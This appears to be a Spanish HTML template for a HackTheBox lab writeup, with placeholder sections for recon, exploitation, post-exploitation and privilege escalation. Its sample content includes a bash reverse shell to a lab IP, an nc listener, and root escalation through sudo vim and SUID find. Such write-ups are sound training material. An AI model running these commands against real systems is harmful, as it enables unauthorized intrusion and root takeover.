@@ -1,0 +1,563 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>LoboShell | Writeup Template</title>
+  <script src="https://cdn.tailwindcss.com"></script>
+  <link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;500;600;700&family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+  <script>
+    tailwind.config = {
+      theme: {
+        extend: {
+          colors: {
+            base: '#0b0912',
+            mantle: '#120e1c',
+            panel: '#171225',
+            border: '#2e2344',
+            textmain: '#d7d0ea',
+            textmuted: '#9b8fb8',
+            accent: '#8a4fff',
+            accent2: '#6d28d9',
+            purpleDeep: '#4b2a8a',
+            redteam: '#d94a4a',
+            blueteam: '#4a6fd9',
+            green: '#7fbf8f',
+            yellow: '#d8c27a',
+          },
+          fontFamily: {
+            mono: ['"JetBrains Mono"', 'monospace'],
+            sans: ['Inter', 'sans-serif'],
+          },
+        },
+      },
+    }
+  </script>
+  <style>
+    html { scroll-behavior: smooth; }
+    body { background: #0b0912; overflow-x: hidden; }
+
+    .aurora {
+      position: fixed; inset: 0; z-index: -1;
+      background:
+        radial-gradient(ellipse 55% 40% at 15% 10%, rgba(138,79,255,0.18), transparent 60%),
+        radial-gradient(ellipse 40% 35% at 85% 15%, rgba(217,74,74,0.07), transparent 60%),
+        radial-gradient(ellipse 50% 40% at 50% 95%, rgba(74,111,217,0.08), transparent 60%);
+      filter: blur(28px);
+      animation: auroraShift 22s ease-in-out infinite alternate;
+    }
+    @keyframes auroraShift {
+      0% { transform: translate(0,0) scale(1); }
+      50% { transform: translate(-1.5%, 1.5%) scale(1.04); }
+      100% { transform: translate(1.5%, -1.5%) scale(1); }
+    }
+
+    #progress {
+      position: fixed; top: 0; left: 0; height: 2px; width: 0%;
+      background: linear-gradient(90deg, #8a4fff, #d94a4a);
+      z-index: 100;
+    }
+
+    .report-section {
+      border-top: 1px solid rgba(46, 35, 68, 0.8);
+      padding-top: 2.25rem;
+      margin-top: 2.25rem;
+    }
+    .report-section:first-of-type {
+      border-top: none;
+      padding-top: 0;
+      margin-top: 0;
+    }
+
+    /* Bloques de código con barra superior */
+    .cmd-block {
+      background: rgba(8, 6, 14, 0.94);
+      border: 1px solid rgba(46, 35, 68, 0.95);
+      border-radius: .65rem;
+      overflow: hidden;
+      margin: 1rem 0;
+    }
+    .cmd-header {
+      display: flex; align-items: center; justify-content: space-between;
+      padding: .45rem .85rem;
+      background: rgba(23, 18, 37, 0.92);
+      border-bottom: 1px solid rgba(46, 35, 68, 0.8);
+      font-family: "JetBrains Mono", monospace;
+      font-size: .68rem;
+      color: #9b8fb8;
+    }
+    .cmd-body {
+      padding: .9rem 1rem;
+      font-family: "JetBrains Mono", monospace;
+      font-size: .8rem;
+      line-height: 1.6;
+      color: #d7d0ea;
+      overflow-x: auto;
+      white-space: pre;
+    }
+
+    /* Resaltado de sintaxis manual dentro de .cmd-body */
+    .c-cmd    { color: #c2a8ff; font-weight: 600; }
+    .c-flag   { color: #d94a4a; }
+    .c-str    { color: #7fbf8f; }
+    .c-comment{ color: #6f6590; font-style: italic; }
+    .c-path   { color: #4a6fd9; }
+    .c-prompt { color: #f38ba8; font-weight: 700; }
+    .c-out    { color: #9b8fb8; }
+
+    /* Bloques de evidencia */
+    .evidence {
+      background: rgba(17, 12, 28, 0.88);
+      border-left: 3px solid #4a6fd9;
+      padding: .85rem 1rem;
+      border-radius: 0 .5rem .5rem 0;
+      font-family: "JetBrains Mono", monospace;
+      font-size: .78rem;
+      color: #b9c8f2;
+      white-space: pre-wrap;
+      margin: 1rem 0;
+    }
+    .evidence.success { border-left-color: #7fbf8f; color: #bfe3c8; background: rgba(20, 35, 24, 0.65); }
+    .evidence.warning { border-left-color: #d8c27a; color: #e6d9a6; background: rgba(35, 30, 18, 0.65); }
+    .evidence.danger  { border-left-color: #d94a4a; color: #f0b3b3; background: rgba(40, 18, 22, 0.65); }
+
+    /* Callouts semánticos */
+    .callout {
+      border-radius: .75rem;
+      padding: .9rem 1.1rem;
+      border: 1px solid;
+      border-left-width: 4px;
+      font-size: .85rem;
+      line-height: 1.55;
+      margin: 1.15rem 0;
+      background: rgba(18, 14, 28, 0.7);
+    }
+    .callout-title {
+      font-family: "JetBrains Mono", monospace;
+      font-size: .7rem;
+      text-transform: uppercase;
+      letter-spacing: .08em;
+      font-weight: 700;
+      margin-bottom: .3rem;
+      display: flex; align-items: center; gap: .4rem;
+    }
+    .callout-info     { border-color: rgba(74,111,217,0.55);  color: #b9c8f2; }
+    .callout-info .callout-title     { color: #6aa8ff; }
+    .callout-warning  { border-color: rgba(216,194,122,0.55); color: #e6d9a6; }
+    .callout-warning .callout-title  { color: #f0d878; }
+    .callout-success  { border-color: rgba(127,191,143,0.55); color: #bfe3c8; }
+    .callout-success .callout-title  { color: #8fd6a0; }
+    .callout-danger   { border-color: rgba(217,74,74,0.55);   color: #f0b3b3; }
+    .callout-danger .callout-title   { color: #ff6b6b; }
+    .callout-critical {
+      border-color: rgba(255, 60, 100, 0.75);
+      color: #ffd0da;
+      background: rgba(45, 12, 24, 0.75);
+    }
+    .callout-critical .callout-title { color: #ff4d7d; }
+    .callout-note     { border-color: rgba(138,79,255,0.55);  color: #d7c8ff; }
+    .callout-note .callout-title     { color: #b59cff; }
+
+    /* Etiquetas */
+    .tag {
+      display: inline-block;
+      font-family: "JetBrains Mono", monospace;
+      font-size: .68rem;
+      padding: .12rem .5rem;
+      border-radius: .25rem;
+      border: 1px solid rgba(138,79,255,0.35);
+      background: rgba(46,35,68,0.7);
+      color: #c2a8ff;
+      text-transform: uppercase;
+      letter-spacing: .04em;
+    }
+    .tag.red    { border-color: rgba(217,74,74,0.45); color: #ff8a8a; background: rgba(45,18,22,0.7); }
+    .tag.blue   { border-color: rgba(74,111,217,0.45); color: #8ab4ff; background: rgba(18,25,45,0.7); }
+    .tag.green  { border-color: rgba(127,191,143,0.45); color: #9fe0b0; background: rgba(18,35,24,0.7); }
+    .tag.yellow { border-color: rgba(216,194,122,0.45); color: #f0d878; background: rgba(38,32,16,0.7); }
+
+    p code, li code, td code {
+      background: rgba(46,35,68,0.6);
+      padding: .1rem .35rem;
+      border-radius: .25rem;
+      color: #c2a8ff;
+      font-family: "JetBrains Mono", monospace;
+      font-size: .82em;
+    }
+
+    /* Marco de ventana tipo terminal para capturas */
+    .img-window {
+      border-radius: .85rem;
+      overflow: hidden;
+      border: 1px solid rgba(46, 35, 68, 0.95);
+      background: rgba(12, 9, 20, 0.9);
+      box-shadow: 0 12px 30px rgba(0,0,0,0.55);
+      margin: 1.25rem 0;
+    }
+    .img-window-bar {
+      display: flex; align-items: center; gap: .4rem;
+      padding: .45rem .75rem;
+      background: rgba(23, 18, 37, 0.95);
+      border-bottom: 1px solid rgba(46, 35, 68, 0.8);
+      font-family: "JetBrains Mono", monospace;
+      font-size: .68rem;
+      color: #9b8fb8;
+    }
+    .dot { width: 9px; height: 9px; border-radius: 9999px; display: inline-block; }
+    .dot.r { background: #d94a4a; }
+    .dot.y { background: #d8c27a; }
+    .dot.g { background: #7fbf8f; }
+
+    /* Imagen normal con marco sutil */
+    .img-frame {
+      border-radius: .85rem;
+      overflow: hidden;
+      border: 1px solid rgba(46, 35, 68, 0.95);
+      transition: border-color .25s ease, box-shadow .25s ease;
+      background: rgba(12, 9, 20, 0.8);
+    }
+    .img-frame:hover {
+      border-color: #8a4fff;
+      box-shadow: 0 0 22px rgba(138,79,255,0.22);
+    }
+    .img-caption {
+      font-family: "JetBrains Mono", monospace;
+      font-size: .7rem;
+      color: #9b8fb8;
+      margin-top: .45rem;
+      text-align: center;
+    }
+
+    /* Zoom hover */
+    .zoom-img { transition: transform .45s ease; }
+    .img-frame:hover .zoom-img { transform: scale(1.05); }
+
+    ::selection { background: #8a4fff; color: #0b0912; }
+    ::-webkit-scrollbar { width: 8px; }
+    ::-webkit-scrollbar-track { background: #120e1c; }
+    ::-webkit-scrollbar-thumb { background: #2e2344; border-radius: 4px; }
+    ::-webkit-scrollbar-thumb:hover { background: #8a4fff; }
+  </style>
+</head>
+
+<body class="text-textmain font-sans">
+
+  <div id="progress"></div>
+  <div class="aurora"></div>
+
+  <!-- Barra superior -->
+  <header class="fixed top-0 left-0 w-full z-50 backdrop-blur-md bg-base/60 border-b border-border/50">
+    <div class="max-w-4xl mx-auto px-4 h-12 flex items-center justify-between text-xs font-mono text-textmuted">
+      <a href="../index.html" class="flex items-center gap-2 group">
+        <img src="../img/loboshell-logo.jpg" alt="LoboShell"
+             class="h-6 w-auto object-contain transition group-hover:drop-shadow-[0_0_8px_rgba(138,79,255,0.8)]" />
+        <span class="text-accent font-semibold group-hover:text-textmain transition">LoboShell</span>
+      </a>
+      <div class="flex items-center gap-4">
+        <a href="../index.html#labs" class="hover:text-accent transition">← Labs</a>
+        <span class="text-border hidden sm:inline">|</span>
+        <div id="clock" class="text-textmain tracking-wider">00:00:00</div>
+      </div>
+    </div>
+  </header>
+
+  <main class="max-w-4xl mx-auto px-4 pt-24 pb-24">
+
+    <!-- CABECERA DEL INFORME -->
+    <div class="mb-10">
+      <div class="flex flex-wrap items-center gap-2 mb-3">
+        <span class="tag">HTB</span>
+        <span class="tag blue">Easy</span>
+        <span class="tag yellow">Linux</span>
+        <span class="tag green">Completada</span>
+      </div>
+
+      <p class="font-mono text-redteam text-xs mb-1">$ ./writeup --target [NOMBRE]</p>
+      <h1 class="text-3xl md:text-5xl font-bold tracking-tight text-textmain">Nombre de la Máquina</h1>
+
+      <div class="mt-4 flex flex-wrap gap-x-6 gap-y-1 text-xs font-mono text-textmuted">
+        <span>Fecha: <span class="text-textmain">DD/MM/AAAA</span></span>
+        <span>Dificultad: <span class="text-textmain">Easy</span></span>
+        <span>Tiempo: <span class="text-textmain">Xh Ym</span></span>
+        <span>IP: <span class="text-textmain">10.10.11.XX</span></span>
+      </div>
+
+      <p class="mt-4 text-textmuted text-sm leading-relaxed max-w-2xl">
+        Resumen ejecutivo breve (2–3 líneas): vector inicial, usuario comprometido y método de escalada a root/SYSTEM.
+      </p>
+    </div>
+
+    <!-- CUERPO DEL INFORME -->
+    <article class="space-y-2">
+
+      <!-- 01 RESUMEN -->
+      <section class="report-section">
+        <h2 class="font-mono text-accent text-sm mb-3">01 // Resumen ejecutivo</h2>
+        <p class="text-textmuted text-sm leading-relaxed">
+          Explicación de alto nivel del compromiso: qué servicios estaban expuestos, qué vulnerabilidad se aprovechó primero y cómo se encadenó con la escalada de privilegios.
+        </p>
+
+        <div class="callout callout-info">
+          <div class="callout-title">ℹ Info</div>
+          Contexto general de la máquina, plataforma, fecha de retiro y por qué es relevante (técnica interesante, vulnerabilidad moderna, etc.).
+        </div>
+      </section>
+
+      <!-- 02 RECONOCIMIENTO -->
+      <section class="report-section">
+        <h2 class="font-mono text-accent text-sm mb-3">02 // Reconocimiento</h2>
+        <p class="text-textmuted text-sm mb-3">
+          Escaneo inicial de red y puertos. Documenta siempre la interfaz de VPN y la IP objetivo.
+        </p>
+
+        <div class="cmd-block">
+          <div class="cmd-header">
+            <span>nmap — full TCP scan</span>
+            <span>bash</span>
+          </div>
+          <div class="cmd-body"><span class="c-prompt">$</span> <span class="c-cmd">nmap</span> <span class="c-flag">-p-</span> <span class="c-flag">--min-rate 5000</span> <span class="c-flag">-T4</span> <span class="c-flag">-oN</span> <span class="c-str">allports.txt</span> <span class="c-path">10.10.11.XX</span>
+
+<span class="c-comment"># Escaneo de servicios y versiones</span>
+<span class="c-prompt">$</span> <span class="c-cmd">nmap</span> <span class="c-flag">-sC</span> <span class="c-flag">-sV</span> <span class="c-flag">-p</span> <span class="c-str">22,80,443</span> <span class="c-flag">-oN</span> <span class="c-str">services.txt</span> <span class="c-path">10.10.11.XX</span></div>
+        </div>
+
+        <div class="evidence"><span class="c-out">PORT     STATE SERVICE VERSION</span>
+<span class="c-out">22/tcp   open  ssh     OpenSSH 8.9p1</span>
+<span class="c-out">80/tcp   open  http    Apache httpd 2.4.52</span>
+<span class="c-out">443/tcp  open  ssl/http Apache httpd 2.4.52</span></div>
+      </section>
+
+      <!-- 03 ENUMERACIÓN -->
+      <section class="report-section">
+        <h2 class="font-mono text-accent text-sm mb-3">03 // Enumeración</h2>
+        <p class="text-textmuted text-sm mb-3">
+          Análisis de cada servicio abierto. Usa subsecciones o párrafos cortos según el vector.
+        </p>
+
+        <h3 class="text-textmain font-semibold text-sm mb-2">Web — Puerto 80</h3>
+
+        <div class="cmd-block">
+          <div class="cmd-header">
+            <span>ffuf — directory fuzz</span>
+            <span>bash</span>
+          </div>
+          <div class="cmd-body"><span class="c-prompt">$</span> <span class="c-cmd">ffuf</span> <span class="c-flag">-u</span> <span class="c-str">http://10.10.11.XX/FUZZ</span> <span class="c-flag">-w</span> <span class="c-path">/usr/share/wordlists/dirb/common.txt</span> <span class="c-flag">-mc</span> <span class="c-str">200,301,302</span></div>
+        </div>
+
+        <div class="evidence"><span class="c-out">admin                   [Status: 301, Size: 312, Words: 20]</span>
+<span class="c-out">uploads                 [Status: 301, Size: 314, Words: 20]</span>
+<span class="c-out">.backup                 [Status: 200, Size: 1024, Words: 150]</span></div>
+
+        <div class="callout callout-warning">
+          <div class="callout-title">⚠ Advertencia</div>
+          Archivo <code>.backup</code> expuesto: posible fuga de credenciales o configuración interna. Descárgalo y analiza su contenido.
+        </div>
+
+        <!-- Imagen tipo ventana de terminal -->
+        <div class="img-window">
+          <div class="img-window-bar">
+            <span class="dot r"></span><span class="dot y"></span><span class="dot g"></span>
+            <span class="ml-2">ffuf — output</span>
+          </div>
+          <img src="https://images.unsplash.com/photo-1526374965328-7f61d4dc18c5?auto=format&fit=crop&w=1200&q=80"
+               alt="ffuf output"
+               class="w-full h-56 object-cover zoom-img" />
+        </div>
+        <p class="img-caption">Fig 1. Resultados de fuzzing de directorios en el puerto 80.</p>
+      </section>
+
+      <!-- 04 EXPLOTACIÓN -->
+      <section class="report-section">
+        <h2 class="font-mono text-accent text-sm mb-3">04 // Explotación inicial</h2>
+        <p class="text-textmuted text-sm mb-3">
+          Pasos exactos desde el hallazgo hasta la obtención de una shell o acceso válido.
+        </p>
+
+        <div class="callout callout-danger">
+          <div class="callout-title">☠ Vector crítico</div>
+          Vulnerabilidad de carga de archivos sin validación de extensión. Permite subir una reverse shell PHP y ejecutarla.
+        </div>
+
+        <div class="cmd-block">
+          <div class="cmd-header">
+            <span>reverse shell — listener</span>
+            <span>bash</span>
+          </div>
+          <div class="cmd-body"><span class="c-prompt">$</span> <span class="c-cmd">nc</span> <span class="c-flag">-lvnp</span> <span class="c-str">4444</span></div>
+        </div>
+
+        <div class="cmd-block">
+          <div class="cmd-header">
+            <span>payload — target</span>
+            <span>bash</span>
+          </div>
+          <div class="cmd-body"><span class="c-prompt">$</span> <span class="c-cmd">bash</span> <span class="c-flag">-i</span> <span class="c-flag">&gt;&amp;</span> <span class="c-path">/dev/tcp/10.10.14.XX/4444</span> <span class="c-str">0&gt;&amp;1</span></div>
+        </div>
+
+        <div class="evidence success"><span class="c-out">$ id</span>
+<span class="c-out">uid=33(www-data) gid=33(www-data) groups=33(www-data)</span></div>
+
+        <!-- Galería de 2 imágenes -->
+        <div class="grid sm:grid-cols-2 gap-4 mt-5">
+          <div class="img-frame">
+            <img src="https://images.unsplash.com/photo-1550751827-4bd374c3f58b?auto=format&fit=crop&w=800&q=80"
+                 alt="Upload form"
+                 class="w-full h-44 object-cover zoom-img" />
+          </div>
+          <div class="img-frame">
+            <img src="https://images.unsplash.com/photo-1555949963-aa79dcee981c?auto=format&fit=crop&w=800&q=80"
+                 alt="Reverse shell"
+                 class="w-full h-44 object-cover zoom-img" />
+          </div>
+        </div>
+        <p class="img-caption">Fig 2. Formulario de carga y shell obtenida como <code>www-data</code>.</p>
+      </section>
+
+      <!-- 05 POST-EXPLOTACIÓN -->
+      <section class="report-section">
+        <h2 class="font-mono text-accent text-sm mb-3">05 // Post-explotación y movimiento</h2>
+        <p class="text-textmuted text-sm mb-3">
+          Estabilización de shell, enumeración local y obtención de credenciales o usuario adicional.
+        </p>
+
+        <div class="cmd-block">
+          <div class="cmd-header">
+            <span>shell stabilization</span>
+            <span>bash</span>
+          </div>
+          <div class="cmd-body"><span class="c-prompt">$</span> <span class="c-cmd">python3</span> <span class="c-flag">-c</span> <span class="c-str">'import pty; pty.spawn("/bin/bash")'</span>
+<span class="c-prompt">$</span> <span class="c-cmd">export</span> <span class="c-str">TERM=xterm</span>
+<span class="c-prompt">$</span> <span class="c-cmd">stty</span> <span class="c-flag">rows</span> <span class="c-str">40</span> <span class="c-flag">cols</span> <span class="c-str">120</span></div>
+        </div>
+
+        <div class="cmd-block">
+          <div class="cmd-header">
+            <span>local enumeration</span>
+            <span>bash</span>
+          </div>
+          <div class="cmd-body"><span class="c-prompt">$</span> <span class="c-cmd">whoami</span> &amp;&amp; <span class="c-cmd">id</span>
+<span class="c-prompt">$</span> <span class="c-cmd">sudo</span> <span class="c-flag">-l</span>
+<span class="c-prompt">$</span> <span class="c-cmd">find</span> <span class="c-path">/</span> <span class="c-flag">-perm -4000</span> <span class="c-flag">-type f</span> <span class="c-str">2&gt;/dev/null</span>
+<span class="c-prompt">$</span> <span class="c-cmd">cat</span> <span class="c-path">/etc/crontab</span></div>
+        </div>
+
+        <div class="evidence warning"><span class="c-out">-rwsr-xr-x 1 root root  /usr/bin/find</span>
+<span class="c-out">-rwsr-xr-x 1 root root  /usr/bin/vim.basic</span></div>
+
+        <div class="callout callout-note">
+          <div class="callout-title">📝 Nota</div>
+          El binario <code>find</code> con SUID permite ejecutar comandos como root usando <code>-exec /bin/sh -p \;</code>.
+        </div>
+      </section>
+
+      <!-- 06 ESCALADA -->
+      <section class="report-section">
+        <h2 class="font-mono text-accent text-sm mb-3">06 // Escalada de privilegios</h2>
+        <p class="text-textmuted text-sm mb-3">
+          Vector final para obtener root / SYSTEM.
+        </p>
+
+        <div class="cmd-block">
+          <div class="cmd-header">
+            <span>privilege escalation</span>
+            <span>bash</span>
+          </div>
+          <div class="cmd-body"><span class="c-comment"># Abuso de vim con permisos sudo</span>
+<span class="c-prompt">$</span> <span class="c-cmd">sudo</span> <span class="c-path">/usr/bin/vim</span> <span class="c-flag">-c</span> <span class="c-str">':!/bin/sh'</span>
+
+<span class="c-comment"># Alternativa: SUID find</span>
+<span class="c-prompt">$</span> <span class="c-path">/usr/bin/find</span> <span class="c-flag">.</span> <span class="c-flag">-exec</span> <span class="c-path">/bin/sh</span> <span class="c-flag">-p</span> <span class="c-flag">\;</span> <span class="c-flag">-quit</span></div>
+        </div>
+
+        <div class="evidence success"><span class="c-out"># id</span>
+<span class="c-out">uid=0(root) gid=0(root) groups=0(root)</span></div>
+
+        <div class="callout callout-critical">
+          <div class="callout-title">🔥 Root obtenido</div>
+          Explica la causa raíz: binario con SUID innecesario, regla sudo demasiado permisiva, cron escribible o capability peligrosa.
+        </div>
+
+        <!-- Imagen a ancho completo con marco -->
+        <div class="img-frame mt-5">
+          <img src="https://images.unsplash.com/photo-1563206767-5b18f218e8de?auto=format&fit=crop&w=1400&q=80"
+               alt="Root shell"
+               class="w-full h-64 object-cover zoom-img" />
+        </div>
+        <p class="img-caption">Fig 3. Shell como root tras la escalada de privilegios.</p>
+      </section>
+
+      <!-- 07 FLAGS -->
+      <section class="report-section">
+        <h2 class="font-mono text-accent text-sm mb-3">07 // Flags</h2>
+
+        <div class="grid sm:grid-cols-2 gap-3 mt-3">
+          <div class="cmd-block m-0">
+            <div class="cmd-header"><span>user.txt</span><span class="tag green">obtenida</span></div>
+            <div class="cmd-body text-green-300">[REDACTED]</div>
+          </div>
+          <div class="cmd-block m-0">
+            <div class="cmd-header"><span>root.txt</span><span class="tag green">obtenida</span></div>
+            <div class="cmd-body text-green-300">[REDACTED]</div>
+          </div>
+        </div>
+
+        <div class="callout callout-warning mt-4">
+          <div class="callout-title">⚠ Ética</div>
+          Las flags reales nunca se publican; se reemplazan por <code>[REDACTED]</code>.
+        </div>
+      </section>
+
+      <!-- 08 LECCIONES -->
+      <section class="report-section">
+        <h2 class="font-mono text-accent text-sm mb-3">08 // Lecciones aprendidas</h2>
+        <ul class="list-disc list-inside text-textmuted text-sm space-y-1.5">
+          <li>Técnica nueva reforzada.</li>
+          <li>Error cometido y cómo se corrigió.</li>
+          <li>Qué harías distinto en una próxima máquina similar.</li>
+          <li>Comando o herramienta que guardarías en tu cheat sheet.</li>
+        </ul>
+      </section>
+
+      <!-- 09 REFERENCIAS -->
+      <section class="report-section">
+        <h2 class="font-mono text-accent text-sm mb-3">09 // Referencias</h2>
+        <ul class="text-textmuted text-sm space-y-1.5">
+          <li>— CVE o documentación oficial relevante.</li>
+          <li>— Writeup de referencia consultado después de resolver.</li>
+          <li>— Repositorio de la herramienta utilizada.</li>
+        </ul>
+      </section>
+
+    </article>
+
+    <!-- NAVEGACIÓN -->
+    <div class="mt-16 pt-6 border-t border-border/50 flex flex-wrap items-center justify-between gap-4">
+      <a href="../index.html#labs" class="text-xs font-mono text-textmuted hover:text-accent transition">← Volver al portafolio</a>
+      <a href="#" class="text-xs font-mono text-accent hover:text-textmain transition">Siguiente writeup →</a>
+    </div>
+
+  </main>
+
+  <footer class="border-t border-border/50 py-6 text-center text-xs text-textmuted font-mono">
+    <span class="text-accent">LoboShell</span> · Reconocer · Analizar · Explotar · Mitigar
+  </footer>
+
+  <script>
+    function updateClock() {
+      const now = new Date();
+      const clock = document.getElementById('clock');
+      if (clock) clock.textContent = now.toLocaleTimeString('es-MX', { hour12: false });
+    }
+    setInterval(updateClock, 1000);
+    updateClock();
+
+    const progress = document.getElementById('progress');
+    window.addEventListener('scroll', () => {
+      const scrollTop = document.documentElement.scrollTop || document.body.scrollTop;
+      const scrollHeight = document.documentElement.scrollHeight - document.documentElement.clientHeight;
+      progress.style.width = (scrollHeight > 0 ? (scrollTop / scrollHeight) * 100 : 0) + '%';
+    });
+  </script>
+
+</body>
+</html>
